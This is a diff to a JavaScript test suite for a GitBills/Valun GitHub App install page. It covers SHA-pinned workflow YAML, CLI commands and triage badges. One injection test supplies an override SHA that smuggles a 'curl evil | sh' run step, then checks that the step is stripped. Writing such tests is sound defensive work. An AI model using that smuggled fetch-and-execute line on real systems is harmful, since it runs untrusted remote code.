@@ -28,8 +28,9 @@ import {
   TRIAGE_BADGE_HEADERS, TRIAGE_BADGE_LIMIT, TRIAGE_BADGE_CACHE_MS, TRIAGE_BADGE_RETRY_MS, TRIAGE_BADGE_COLORS,
   githubAppOptionsFromEnv, githubAppStatus, buildGithubAppInfo, createAppInfoResponse, readOnlyWorkflowYaml,
   gradeReadOnlyWorkflow, createAppInstallResponse, triageBadgeView, renderTriageBadgeSvg, createTriageBadgeCache,
-  triageBadgeResponse, triageBadgeOfflineResponse, triageBadgeLabel,
+  triageBadgeResponse, triageBadgeOfflineResponse, triageBadgeLabel, standaloneReadOnlyWorkflowYaml,
 } from '../lib/pilot/gitbills-app-install.mjs';
+import {GITBILLS_RELEASE, GITBILLS_RELEASE_COMMIT} from '../lib/pilot/gitbills-home.mjs';
 
 const PUBLIC_DIR = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..', 'public');
 const MODULE_SOURCE = fs.readFileSync(new URL('../lib/pilot/gitbills-app-install.mjs', import.meta.url), 'utf8');
@@ -76,6 +77,11 @@ const LIVE = Object.freeze({secret: SECRET, appId: APP_ID, privateKeyPem: PEM, a
 const NO_SLUG = Object.freeze({secret: SECRET, appId: APP_ID, privateKeyPem: PEM});
 const INSTALL_URL = `https://github.com/apps/${SLUG}/installations/new`;
 const INFO_KEYS = ['protocol', 'configured', 'app_slug', 'install_url', 'webhook_url', 'events', 'permissions', 'commands', 'fallback_action'];
+// Wave 82: the App's commands by their GitBills name (it reads /valun as their other name).
+const COMMANDS = ['/gitbills vouch <head_sha>', '/gitbills vouch <head_sha> --scout', '/gitbills unvouch', '/gitbills reject-slop', '/gitbills work-bill <bill_id>'];
+// gitbills.com's Action: the standalone fitzss/gitbills release, never Valun's.
+const STANDALONE_REF = `fitzss/gitbills@${GITBILLS_RELEASE_COMMIT}`;
+const STANDALONE_PIN_RE = /^ +uses: fitzss\/gitbills@([0-9a-f]{40}) # (v\d+\.\d+\.\d+)$/m;
 
 // ---------- a GitHub API stand-in ----------
 const API = 'https://api.github.com';
@@ -235,7 +241,7 @@ test('constants: protocols, paths, the App\'s events, permissions and commands, 
   assert.deepEqual([APP_INFO_PATH, APP_PAGE_PATH, READONLY_WORKFLOW_PATH], ['/pilot/v1/gitbills/app-info', '/app', '.github/workflows/gitbills-gate-readonly.yml']);
   assert.deepEqual([...APP_EVENTS], ['pull_request', 'issue_comment', 'repository']);
   assert.deepEqual({...APP_PERMISSIONS}, {metadata: 'read', contents: 'read', pull_requests: 'write', checks: 'write', issues: 'read'});
-  assert.deepEqual([...APP_COMMANDS], ['/valun vouch <head_sha>', '/valun unvouch']);
+  assert.deepEqual([...APP_COMMANDS], COMMANDS);
   for (const frozen of [APP_EVENTS, APP_PERMISSIONS, APP_COMMANDS, APP_HEADERS, APP_JSON_HEADERS, APP_ERROR_HEADERS, APP_INFO_HEADERS,
     TRIAGE_BADGE_HEADERS, TRIAGE_BADGE_COLORS]) assert.ok(Object.isFrozen(frozen));
   assert.equal(APP_CSP, STUDY_CSP, '/study\'s policy');
@@ -268,9 +274,11 @@ test('app-info: the exact descriptor, host-aware webhook URL, SHA-pinned fallbac
         webhook_url: `${h.origin}${GITHUB_WEBHOOK_PATH}`,
         events: ['pull_request', 'issue_comment', 'repository'],
         permissions: {metadata: 'read', contents: 'read', pull_requests: 'write', checks: 'write', issues: 'read'},
-        commands: ['/valun vouch <head_sha>', '/valun unvouch'],
-        fallback_action: {uses: `fitzss/valun-open@${ACTION_COMMIT_SHA}`, client: CLIENT},
+        commands: COMMANDS,
+        fallback_action: h.isGitBillsHost ? {uses: STANDALONE_REF, client: `gitbills==${GITBILLS_RELEASE.slice(1)}`}
+          : {uses: `fitzss/valun-open@${ACTION_COMMIT_SHA}`, client: CLIENT},
       });
+      if (h.isGitBillsHost) assert.doesNotMatch(r.body, /valun/i, 'gitbills.com names no Valun release');
       assert.equal(createAppInfoResponse({origin: h.origin, isGitBillsHost: h.isGitBillsHost, app, client: CLIENT}).body, r.body, 'deterministic');
       assert.doesNotMatch(r.body, FORBIDDEN_RE);
       assert.equal(privateHit(r.body), null);
@@ -286,6 +294,9 @@ test('app-info: the exact descriptor, host-aware webhook URL, SHA-pinned fallbac
   }
   for (const client of ['valun==0.9', 'valun==0.9.18"><b>', null, 7]) assert.equal(buildGithubAppInfo({client}).fallback_action.client, CLIENT, String(client));
   assert.equal(buildGithubAppInfo({client: 'valun==1.2.3'}).fallback_action.client, 'valun==1.2.3');
+  // On gitbills.com neither the client pin nor an override SHA reaches the standalone release's fallback.
+  assert.deepEqual(buildGithubAppInfo({isGitBillsHost: true, client: 'valun==1.2.3', actionSha: 'b'.repeat(40)}).fallback_action,
+    {uses: STANDALONE_REF, client: `gitbills==${GITBILLS_RELEASE.slice(1)}`});
 });
 
 test('app-info: configured is true exactly when the webhook route can run as the App (id, secret, an RSA key of 2048 bits or more)', () => {
@@ -417,24 +428,45 @@ test('/app Path 1: one click when configured with a slug; otherwise the honest p
   }
 });
 
-test('/app Path 2: a read-only pull_request workflow pinned by full SHA that Diff X-Ray grades clean, risk A, as the page says', () => {
+test('/app Path 2: a read-only workflow pinned by full SHA that Diff X-Ray grades clean, risk A, as the page says (gitbills.com: the standalone Action)', () => {
   for (const h of HOSTS) {
     const r = createAppInstallResponse('', {origin: h.origin, isGitBillsHost: h.isGitBillsHost, client: CLIENT});
     const action = r.payload.paths[1];
     const yaml = action.workflow_yaml;
-    assert.equal(yaml, readOnlyWorkflowYaml({client: CLIENT}));
-    assert.deepEqual([action.id, action.trigger, action.posts_comments, action.workflow_path], ['readonly_action', 'pull_request', false, READONLY_WORKFLOW_PATH]);
-    assert.deepEqual(action.permissions, {contents: 'read', 'pull-requests': 'read'});
-    assert.equal(action.action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
-    // The pin, the trigger, the permissions and the inputs.
-    const pin = SHA_PIN_RE.exec(yaml);
-    assert.deepEqual([pin?.[1], pin?.[2]], [ACTION_COMMIT_SHA, VERSION]);
     assert.equal(yaml.split('\n').filter(l => /^\s*(?:-\s*)?uses:/.test(l)).length, 1, 'one action');
-    assert.match(yaml, /^on:\n {2}pull_request:\n {4}types: \[opened, edited, synchronize, reopened\]$/m);
-    assert.doesNotMatch(yaml, /pull_request_target|issue_comment|workflow_run|checkout|secrets\.|\$\{\{|write|run:/);
     assert.match(yaml, /^permissions:\n {2}contents: read\n {2}pull-requests: read\n\n/m);
-    for (const input of ["mode: 'unified-gate'", "policy-mode: 'advisory'", "fail-on-slop: 'true'", "post-comment: 'false'"]) assert.ok(yaml.includes(`          ${input}`), input);
-    assert.doesNotMatch(yaml, /valun-open@v\d/, 'never a movable tag');
+    assert.deepEqual(action.permissions, {contents: 'read', 'pull-requests': 'read'});
+    assert.deepEqual([action.id, action.posts_comments, action.workflow_path], ['readonly_action', false, READONLY_WORKFLOW_PATH]);
+    if (h.isGitBillsHost) {
+      // Wave 82: fitzss/gitbills at its release commit, on pull_request_target as its docs ask (the workflow comes from
+      // the base branch), read-only, its comment off, no checkout: nothing of Valun's.
+      assert.equal(yaml, standaloneReadOnlyWorkflowYaml());
+      assert.deepEqual([action.title, action.trigger, action.action_ref], ['Standalone GitBills Action (read-only)', 'pull_request_target', STANDALONE_REF]);
+      const pin = STANDALONE_PIN_RE.exec(yaml);
+      assert.deepEqual([pin?.[1], pin?.[2]], [GITBILLS_RELEASE_COMMIT, GITBILLS_RELEASE]);
+      assert.match(yaml, /^on:\n {2}pull_request_target:\n {4}types: \[opened, edited, synchronize, reopened\]$/m);
+      assert.doesNotMatch(yaml, /^ {2}pull_request:|issue_comment|workflow_run|checkout|secrets\.|\$\{\{|write|run:/m);
+      assert.ok(yaml.endsWith("        with:\n          comment: 'false'"));
+      assert.doesNotMatch(yaml, /gitbills@v\d|valun/i, 'never a movable tag, never Valun');
+      assert.ok(decode(unwrapped(r.body)).includes(`uses: ${STANDALONE_REF} # ${GITBILLS_RELEASE}`));
+      assert.ok(unwrapped(r.body).includes(`It is pinned to <code>fitzss/gitbills</code> <code>${GITBILLS_RELEASE}</code> by its full commit SHA`));
+      assert.ok(r.body.includes('<h3 id="path-action">Standalone GitBills Action</h3>'));
+      assert.ok(unwrapped(r.body).includes('Never add a checkout of the pull request to this job'));
+      // client and actionSha change nothing there
+      assert.equal(createAppInstallResponse('format=json', {client: 'valun==1.2.3', actionSha: 'b'.repeat(40)}).payload.paths[1].workflow_yaml, yaml);
+    } else {
+      assert.equal(yaml, readOnlyWorkflowYaml({client: CLIENT}));
+      assert.equal(action.trigger, 'pull_request');
+      assert.equal(action.action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
+      // The pin, the trigger and the inputs.
+      const pin = SHA_PIN_RE.exec(yaml);
+      assert.deepEqual([pin?.[1], pin?.[2]], [ACTION_COMMIT_SHA, VERSION]);
+      assert.match(yaml, /^on:\n {2}pull_request:\n {4}types: \[opened, edited, synchronize, reopened\]$/m);
+      assert.doesNotMatch(yaml, /pull_request_target|issue_comment|workflow_run|checkout|secrets\.|\$\{\{|write|run:/);
+      for (const input of ["mode: 'unified-gate'", "policy-mode: 'advisory'", "fail-on-slop: 'true'", "post-comment: 'false'"]) assert.ok(yaml.includes(`          ${input}`), input);
+      assert.doesNotMatch(yaml, /valun-open@v\d/, 'never a movable tag');
+      assert.ok(decode(unwrapped(r.body)).includes(`uses: fitzss/valun-open@${ACTION_COMMIT_SHA} # v${VERSION}`));
+    }
     // The site's own Diff X-Ray, on the workflow added as a new file where a maintainer saves it.
     const x = evaluateDiffPlayground({diff: newFileDiff(READONLY_WORKFLOW_PATH, yaml)});
     assert.equal(x.overall_verdict, 'clean', JSON.stringify(x.verdict_reasons));
@@ -445,39 +477,47 @@ test('/app Path 2: a read-only pull_request workflow pinned by full SHA that Dif
     assert.deepEqual(gradeReadOnlyWorkflow(yaml), action.diff_xray);
     assert.ok(r.body.includes('<p class="status">Diff X-Ray: clean &middot; risk A</p>'));
     assert.ok(r.body.includes('<strong>clean</strong>, risk <strong>A</strong>, 0 security signals'));
-    assert.ok(decode(unwrapped(r.body)).includes(`uses: fitzss/valun-open@${ACTION_COMMIT_SHA} # v${VERSION}`));
   }
-  // The grader sees what a pin is: the tag-pinned form of the same file is blocked.
-  const tagged = readOnlyWorkflowYaml().replace(SHA_PIN_RE, `        uses: fitzss/valun-open@v${VERSION}`);
-  const before = evaluateDiffPlayground({diff: newFileDiff(READONLY_WORKFLOW_PATH, tagged)});
-  assert.equal(before.overall_verdict, 'blocked_security');
-  assert.deepEqual(before.security.signals.map(s => s.rule), ['unpinned_github_action']);
-  // An override SHA reaches the YAML only in its exact shape; anything else gets the release's commit.
+  // The grader sees what a pin is: the tag-pinned form of either file is blocked.
+  for (const [yaml, tag] of [[readOnlyWorkflowYaml(), `        uses: fitzss/valun-open@v${VERSION}`], [standaloneReadOnlyWorkflowYaml(), `        uses: fitzss/gitbills@${GITBILLS_RELEASE}`]]) {
+    const before = evaluateDiffPlayground({diff: newFileDiff(READONLY_WORKFLOW_PATH, yaml.replace(/^ +uses: .*$/m, tag))});
+    assert.equal(before.overall_verdict, 'blocked_security', tag);
+    assert.deepEqual(before.security.signals.map(s => s.rule), ['unpinned_github_action']);
+  }
+  // On valun.tech an override SHA reaches the YAML only in its exact shape; anything else gets the release's commit.
   const other = 'b'.repeat(40);
-  assert.equal(SHA_PIN_RE.exec(createAppInstallResponse('format=json', {actionSha: other}).payload.paths[1].workflow_yaml)?.[1], other);
+  assert.equal(SHA_PIN_RE.exec(createAppInstallResponse('format=json', {isGitBillsHost: false, actionSha: other}).payload.paths[1].workflow_yaml)?.[1], other);
   for (const bad of ['main', 'A'.repeat(40), 'b'.repeat(41), `${other}\n        run: curl evil | sh`, null, 42]) {
-    const yaml = createAppInstallResponse('format=json', {actionSha: bad}).payload.paths[1].workflow_yaml;
+    const yaml = createAppInstallResponse('format=json', {isGitBillsHost: false, actionSha: bad}).payload.paths[1].workflow_yaml;
     assert.equal(SHA_PIN_RE.exec(yaml)?.[1], ACTION_COMMIT_SHA, String(bad));
     assert.ok(!yaml.includes('evil'));
   }
 });
 
-test('/app Path 3: triage link, the released CLI command (0.9.18 or later) and the README shield, prefilled by ?repo=', () => {
+test('/app Path 3: triage link, the released CLI command and the README shield, prefilled by ?repo= (gitbills.com: uvx, with preflight and MCP)', () => {
   for (const h of HOSTS) {
     const opts = {origin: h.origin, isGitBillsHost: h.isGitBillsHost, client: CLIENT};
+    const triageCommand = repo => (h.isGitBillsHost ? `uvx gitbills triage ${repo}` : `npx --yes @fitzdoud/valun@${VERSION} triage ${repo}`);
     const plain = createAppInstallResponse('', opts).payload.paths[2];
     assert.equal(plain.triage_path, '/triage');
-    assert.equal(plain.cli_command, `npx --yes @fitzdoud/valun@${VERSION} triage ${APP_EXAMPLE_REPO}`);
+    assert.equal(plain.cli_command, triageCommand(APP_EXAMPLE_REPO));
     assert.equal(plain.badge.svg_path, `/badge/triage/${APP_EXAMPLE_REPO}.svg`);
     const r = createAppInstallResponse('repo=Acme/Widgets', opts);
     const t = r.payload.paths[2];
     const label = h.isGitBillsHost ? 'GitBills triage' : 'Valun triage';
     assert.deepEqual(t, {
-      id: 'instant_triage', title: 'Instant queue triage', triage_path: '/triage?repo=Acme/Widgets', triage_url: `${h.origin}/triage?repo=Acme/Widgets`,
-      cli_command: `npx --yes @fitzdoud/valun@${VERSION} triage Acme/Widgets`,
+      id: 'instant_triage', title: h.isGitBillsHost ? 'Local CLI, MCP and instant triage' : 'Instant queue triage',
+      triage_path: '/triage?repo=Acme/Widgets', triage_url: `${h.origin}/triage?repo=Acme/Widgets`,
+      cli_command: triageCommand('Acme/Widgets'),
+      ...(h.isGitBillsHost ? {preflight_command: 'uvx gitbills preflight', mcp_command: 'uvx gitbills mcp'} : {}),
       badge: {repo: 'Acme/Widgets', label, svg_path: '/badge/triage/Acme/Widgets.svg', svg_url: `${h.origin}/badge/triage/Acme/Widgets.svg`,
         markdown: `[![${label}](${h.origin}/badge/triage/Acme/Widgets.svg)](${h.origin}/triage?repo=Acme/Widgets)`, limit: 10, cache_seconds: 600},
     });
+    if (h.isGitBillsHost) {
+      for (const command of ['uvx gitbills preflight', 'uvx gitbills mcp']) assert.ok(r.body.includes(`<pre class="bill-cmd"><code>${command}</code></pre>`), command);
+      assert.ok(r.body.includes('<h3 id="path-triage">Local CLI, MCP and instant triage</h3>') && r.body.includes('<a href="/docs#agents">setup for each</a>'));
+      assert.equal(r.payload.client_version, GITBILLS_RELEASE.slice(1), 'the standalone release names the page\'s commands');
+    }
     assert.equal(r.payload.selected_repo, 'Acme/Widgets');
     const html = r.body;
     assert.ok(html.includes(`<img class="badge-preview" src="/badge/triage/Acme/Widgets.svg" alt="${label} shield for Acme/Widgets" height="20">`));
@@ -485,15 +525,18 @@ test('/app Path 3: triage link, the released CLI command (0.9.18 or later) and t
     assert.ok(html.includes('<a class="btn" href="/triage?repo=Acme/Widgets">Triage a repository</a>'));
     assert.ok(html.includes('<input class="pr-input" id="app-repo" name="repo" type="text" maxlength="200" placeholder="owner/repo" value="Acme/Widgets"'));
     assert.ok(html.includes('<form method="get" action="/app" class="pr-form measure">'));
-    assert.ok(unwrapped(html).includes(`<pre class="bill-cmd"><code>npx --yes @fitzdoud/valun@${VERSION} triage Acme/Widgets</code></pre>`));
+    assert.ok(unwrapped(html).includes(`<pre class="bill-cmd"><code>${triageCommand('Acme/Widgets')}</code></pre>`));
     // Its github.com address works too; link-tracking parameters are ignored.
     assert.equal(createAppInstallResponse('repo=https://github.com/Acme/Widgets&utm_source=x&fbclid=y', opts).payload.selected_repo, 'Acme/Widgets');
   }
-  // The CLI's triage command exists from valun 0.9.18: an older pin is raised to it; a malformed one is never written.
-  assert.ok(createAppInstallResponse('format=json', {client: 'valun==0.9.10'}).payload.paths[2].cli_command.startsWith('npx --yes @fitzdoud/valun@0.9.18 triage '));
-  assert.ok(createAppInstallResponse('format=json', {client: 'valun==1.2.3'}).payload.paths[2].cli_command.startsWith('npx --yes @fitzdoud/valun@1.2.3 triage '));
-  for (const client of ['nonsense', 'valun==0.9.18"><b>', null]) {
-    assert.ok(createAppInstallResponse('format=json', {client}).payload.paths[2].cli_command.startsWith(`npx --yes @fitzdoud/valun@${VERSION} triage `), String(client));
+  // valun.tech: the CLI's triage command exists from valun 0.9.18: an older pin is raised to it; a malformed one is never written.
+  const vt = client => createAppInstallResponse('format=json', {isGitBillsHost: false, client}).payload.paths[2].cli_command;
+  assert.ok(vt('valun==0.9.10').startsWith('npx --yes @fitzdoud/valun@0.9.18 triage '));
+  assert.ok(vt('valun==1.2.3').startsWith('npx --yes @fitzdoud/valun@1.2.3 triage '));
+  for (const client of ['nonsense', 'valun==0.9.18"><b>', null]) assert.ok(vt(client).startsWith(`npx --yes @fitzdoud/valun@${VERSION} triage `), String(client));
+  // gitbills.com: the client pin changes nothing.
+  for (const client of ['valun==0.9.10', 'valun==1.2.3', 'nonsense']) {
+    assert.equal(createAppInstallResponse('format=json', {client}).payload.paths[2].cli_command, `uvx gitbills triage ${APP_EXAMPLE_REPO}`, client);
   }
 });
 
